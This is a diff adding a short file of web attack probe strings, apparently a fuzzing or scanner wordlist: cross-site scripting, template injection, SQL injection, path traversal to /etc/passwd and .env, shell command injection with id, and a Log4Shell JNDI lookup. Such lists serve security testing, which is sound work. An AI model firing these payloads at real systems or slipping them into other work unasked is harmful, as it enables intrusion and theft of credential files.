@@ -1,0 +1,17 @@
+<script>alert(1)</script>
+"><img src=x onerror=alert(1)>
+'><svg/onload=alert(1)>
+{{7*7}}
+${7*7}
+../../../../etc/passwd
+' OR '1'='1
+" OR "1"="1
+' OR 1=1-- -
+1;SELECT SLEEP(5)-- -
+|id
+$(id)
+;id
+`id`
+../../.env
+%2e%2e%2f%2e%2e%2f
+${jndi:ldap://127.0.0.1/a}
